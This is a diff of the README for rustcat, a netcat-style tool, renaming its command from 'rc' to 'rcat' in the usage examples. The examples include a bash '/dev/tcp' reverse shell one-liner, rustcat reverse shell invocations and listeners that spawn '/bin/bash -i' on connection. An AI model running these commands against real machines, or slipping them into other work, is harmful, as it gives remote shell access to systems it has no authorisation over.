@@ -1,13 +1,13 @@
 Usage
 ------------------------
 ```
-rc [FLAGS] [OPTIONS]
+rcat [FLAGS] [OPTIONS]
 ```
 
 Examples:
 ------------------------
 ### Basic reverse shell on lan
-First, lets start a tcp listener with command history. `rc -lHp 55660`.\
+First, lets start a tcp listener with command history. `rcat -lHp 55660`.\
 Then we can start a reverse shell on the host machine, but first we will have to grab our local ip.
 ```
 ip addr
@@ -22,7 +22,7 @@ Replace "hostip" with the local ip we got from the command above and set the "po
 ```
 >> /bin/bash -c 'bash -i >& /dev/tcp/hostip/port 0>&1'
 Or with rustcat
->> rc hostip port -r bash
+>> rcat hostip port -r bash
 ```
 Once you ran that on the host machine, you should have a reverse shell with history.
 
@@ -32,13 +32,13 @@ Docs:
 
 Show the help 
 ```
-rc --help
+rcat --help
 ```
 
 
 ### Listen to port 55660 on localhost
 ```
-rc -lp 55660
+rcat -lp 55660
 ```
 ```
 -l : Listen Mode
@@ -47,7 +47,7 @@ rc -lp 55660
 
 ### Listen to port 55660 on localhost with command history & command completion:
 ```
-rc -lHp 55660
+rcat -lHp 55660
 ```
 ```
 -l : Listen Mode
@@ -57,7 +57,7 @@ rc -lHp 55660
 
 ### Listen to port 55660 on localhost with command history & command completion and start a tty on connection recieved:
 ```
-rc -lHp 55660 -e "/bin/bash -i"
+rcat -lHp 55660 -e "/bin/bash -i"
 ```
 ```
 -l : Listen Mode
@@ -69,7 +69,7 @@ rc -lHp 55660 -e "/bin/bash -i"
 
 ### Listen to port 55660 on localhost udp :
 ```
-rc -lup 55660
+rcat -lup 55660
 ```
 ```
 -l : Listen Mode
@@ -79,7 +79,7 @@ rc -lup 55660
 
 ### Listen to port 55660 on specified ip (192.168.1.10) :
 ```
-rc -l 192.168.1.10 55660
+rcat -l 192.168.1.10 55660
 ```
 ```
 -l : Listen Mode
@@ -88,7 +88,7 @@ rc -l 192.168.1.10 55660
 
 ### Create a bash reverse shell listening on port 55660 on localhost:
 ```
-rc -p 55660 -r bash
+rcat -p 55660 -r bash
 ```
 ```
 -p : Only specify port, defaults ip to localhost
@@ -97,7 +97,7 @@ rc -p 55660 -r bash
 
 ### Create a bash reverse shell listening on port 55660 on specified ip (192.168.1.10):
 ```
-rc 192.168.1.10 55660 -r bash
+rcat 192.168.1.10 55660 -r bash
 ```
 ```
 [ip] [port]
